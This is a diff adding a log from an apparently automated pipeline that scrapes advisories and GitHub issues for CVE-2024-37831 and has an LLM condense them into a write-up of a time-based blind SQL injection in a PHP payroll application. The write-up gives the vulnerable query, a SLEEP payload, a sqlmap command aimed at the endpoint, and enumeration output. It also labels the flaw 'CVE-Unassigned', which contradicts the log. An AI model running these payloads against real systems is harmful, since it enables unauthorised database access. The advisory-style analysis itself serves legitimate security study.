@@ -1,0 +1,61 @@
+2026-08-09 18:42:23,334 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-28q6-w24q-3hph
+2026-08-09 18:42:23,334 - INFO     - Advisory ID: GHSA-28q6-w24q-3hph
+2026-08-09 18:42:23,336 - INFO     - Fetching via web scraping...
+2026-08-09 18:42:24,321 - INFO     - Found CVE ID(s): CVE-2024-37831
+2026-08-09 18:42:24,323 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 18:42:25,113 - INFO     - Detected GitHub Issue URL: https://github.com/ganzhi-qcy/cve/issues/5
+2026-08-09 18:42:25,113 - INFO     - Repository: ganzhi-qcy/cve, Issue: #5
+2026-08-09 18:42:40,124 - INFO     - Found CVE ID(s): CVE-2024-37831
+2026-08-09 18:42:40,126 - INFO     -   Found 0 image(s) in issue
+2026-08-09 18:42:40,127 - INFO     - Successfully extracted content from GitHub Issue
+2026-08-09 18:42:42,927 - INFO     - Detected GitHub Issue URL: https://github.com/sb-qcy/cve/issues/2
+2026-08-09 18:42:42,927 - INFO     - Repository: sb-qcy/cve, Issue: #2
+2026-08-09 18:42:58,116 - INFO     -   Found 3 image(s) in issue
+2026-08-09 18:42:58,116 - INFO     -   Processing image 1/3 with Gemini Vision: 1
+2026-08-09 18:43:00,901 - INFO     -     ✓ Gemini Vision extracted 1325 chars
+2026-08-09 18:43:00,901 - INFO     -   Processing image 2/3 with Gemini Vision: 2
+2026-08-09 18:43:03,155 - INFO     -     ✓ Gemini Vision extracted 886 chars
+2026-08-09 18:43:03,155 - INFO     -   Processing image 3/3 with Gemini Vision: 2
+2026-08-09 18:43:05,703 - INFO     -     ✓ Gemini Vision extracted 883 chars
+2026-08-09 18:43:05,703 - INFO     - Successfully extracted content from GitHub Issue
+2026-08-09 18:43:06,237 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 18:43:09,174 - INFO     - Distilled thought-template:
+### Vulnerability Class: Time-Based Blind SQL Injection in Payroll Management System Project In PHP V1.0 (CVE-Unassigned, CWE-89)
+
+**Core Principle / Root Cause**: The application directly concatenates untrusted user input from the HTTP `GET` parameter (`id`) directly into a dynamic SQL query string without prior validation, sanitization, or parameterization. This allows attackers to manipulate the intended query logic and execute arbitrary SQL commands against the backend database.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerable feature is accessed via the application's routing parameter, specifically targeting the `payroll_items` page with an unvalidated `id` parameter: `http://<target>/index.php?page=payroll_items&id=<payload>`.
+- **Injection Vector**: The `id` query parameter retrieved via `$_GET['id']` is interpolated directly into a MySQL `SELECT` statement (`SELECT * FROM payroll where id = ...`).
+- **Payload Structure**: Because output is not directly reflected in the application response, attackers rely on time-based blind SQL injection techniques (such as `AND (SELECT * FROM (SELECT(SLEEP(5)))...)`) to infer database contents and states based on response latency.
+
+**Detection / Verification Strategy**:
+- **Automated Scanning**: Identify endpoints accepting numeric or identifier parameters that interact with backend database queries. Use automated scanners like `sqlmap` targeting the specific parameter to detect time-based blind injection anomalies.
+- **Verification Command**: Run an automated probe against the exposed endpoint to confirm response delays:
+  ```bash
+  sqlmap -u "http://<target_ip>:<port>/index.php?page=payroll_items&id=1" --batch --dbs
+  ```
+
+**Concrete Example Analysis**:
+- **Vulnerable Code Snippet**: 
+  The vulnerability stems from `payroll_items.php`, where the `id` parameter from the URL query string is appended to the SQL string without constraints:
+  ```php
+  <?php include('db_connect.php') ?>
+  <?php
+      $pay = $conn->query("SELECT * FROM payroll where id = ".$_GET['id'])->fetch_array();
+      $pt = array(1=>"Monhtly",2=>"Semi-Monthly");
+  ?>
+  ```
+- **Exploit & Verification Outcome**: 
+  Running `sqlmap` against the vulnerable parameter confirmed the flaw. The tool identified the backend database as MySQL and successfully determined that the `id` parameter is vulnerable to time-based blind SQL injection, outputting detection telemetry confirming backend DBMS identification and the capability to enumerate database schemas:
+  ```text
+  Parameter: id (GET)
+      Type: time-based blind
+      Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+      Payload: page=payroll_items&id=1 AND (SELECT 2654 FROM (SELECT(SLEEP(5)))QGWw)
+
+  [15:35:46] [INFO] the back-end DBMS is MySQL
+  web application technology: PHP 5.6.9, PHP, Apache 2.4.39
+  back-end DBMS: MySQL >= 5.0.12
+  [15:35:46] [INFO] fetching database names
+  ```
